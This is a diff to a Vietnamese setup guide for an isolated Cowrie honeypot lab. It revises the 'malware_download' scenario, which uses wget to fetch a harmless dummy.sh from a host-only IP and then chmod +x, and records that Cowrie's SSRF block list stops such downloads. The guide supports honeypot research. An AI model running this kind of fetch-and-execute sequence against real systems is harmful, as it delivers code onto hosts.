@@ -43,14 +43,18 @@ Thử từ host (sau giai đoạn 2): `ssh -p 2222 root@192.168.56.10` (mật kh
 
 ## 4. Payload giả cho kịch bản `malware_download`
 
-Kịch bản chạy `wget http://192.168.56.1:8000/dummy.sh` bên trong honeypot. Tệp ở [`payload/dummy.sh`](payload/dummy.sh) chỉ `echo` một dòng, vô hại. Phục vụ từ **host** và chỉ bind vào IP host-only:
-```powershell
-python -m http.server 8000 --bind 192.168.56.1 --directory sandbox\cowrie_static\payload
-```
-Cowrie tải tệp này thật (lưu ở `var/lib/cowrie/downloads/`), nhưng chỉ tới được máy host trong lab. Không đặt mẫu mã độc thật vào thư mục `payload/`.
+Kịch bản chạy `wget http://192.168.56.1:8000/dummy.sh` bên trong honeypot. Tệp ở [`payload/dummy.sh`](payload/dummy.sh) chỉ `echo` một dòng, vô hại. Không đặt mẫu mã độc thật vào thư mục `payload/`.
+
+> **Giới hạn đã kiểm chứng (smoke test 2026-12-24, Cowrie `d203e8e5`):** Cowrie bản này **chặn cứng** `wget`/`curl` tới địa chỉ riêng (`10/8`, `172.16/12`, `192.168/16`, loopback...) bằng danh sách `BLOCKED_IPS` trong `src/cowrie/core/network.py` (chống SSRF), không có khóa cấu hình để tắt. Hệ quả: `wget` tới `192.168.56.1` luôn thất bại với `cowrie.session.file_download.failed: address not allowed`, **host không nhận được request nào**, không có tệp trong `var/lib/cowrie/downloads/`, và `./dummy.sh` báo `command not found`. Ta **giữ nguyên hành vi này** (bản tĩnh = mặc định, không vá mã) và áp dụng như nhau cho bản adaptive.
+>
+> Phiên `malware_download` vẫn hợp lệ và có nhãn: có lệnh `wget`, `chmod +x`, URL trong lệnh và sự kiện `file_download.failed`. Vì vậy máy chủ HTTP trên host **không bắt buộc**; nếu muốn bật (không có tác dụng với Cowrie mặc định), chỉ bind vào IP host-only:
+> ```powershell
+> python -m http.server 8000 --bind 192.168.56.1 --directory sandbox\cowrie_static\payload
+> ```
 
 ## 5. Trước khi chụp snapshot `s2-lab-clean-isolated`
 
 ```bash
 cowrie stop && rm -f var/log/cowrie/cowrie.json* var/log/cowrie/cowrie.log* var/lib/cowrie/downloads/* && cowrie start
 ```
+ 
